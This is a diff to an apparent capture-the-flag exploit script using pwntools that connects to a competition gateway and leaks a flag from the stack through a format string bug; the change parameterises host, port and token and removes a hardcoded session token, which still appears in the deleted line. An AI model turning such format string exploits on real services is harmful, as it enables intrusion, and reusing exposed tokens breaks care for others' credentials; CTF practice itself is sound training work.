@@ -1,14 +1,16 @@
+import argparse
+
 from pwn import remote
 
 
 HOST = "gateway.sanchoi.iahn.hanoi.vn"
 PORT = 30037
-TOKEN = "eyJleHAiOjE3NzU4NzM1MjIsInJvdXRlIjoidGVhbS0xMC0zLXB3bmZvcm1hdHN0cmluZy0xNzc1ODcxNzE1In0.H2HOwJ2CqX9Sjra7WNqhQifNBTLwhFL9iwlV6UdXWJM"
+DEFAULT_TOKEN = "<replace-me>"
 
 
-def get_session():
-    io = remote(HOST, PORT)
-    io.sendline(TOKEN.encode())
+def get_session(host: str, port: int, token: str):
+    io = remote(host, port)
+    io.sendline(token.encode())
     return io
 
 
@@ -25,8 +27,8 @@ def hex_to_ascii(hex_val: str) -> str:
         return ""
 
 
-def exploit():
-    io = get_session()
+def exploit(host: str, port: int, token: str):
+    io = get_session(host, port, token)
     io.recvuntil(b"Diagnostic Query):")
 
     # Leak a slice of stack values that contains the flag bytes.
@@ -43,4 +45,9 @@ def exploit():
 
 
 if __name__ == "__main__":
-    exploit()
+    parser = argparse.ArgumentParser(description="Leak the flag via a format string bug.")
+    parser.add_argument("--host", default=HOST)
+    parser.add_argument("--port", type=int, default=PORT)
+    parser.add_argument("--token", default=DEFAULT_TOKEN)
+    args = parser.parse_args()
+    exploit(args.host, args.port, args.token)
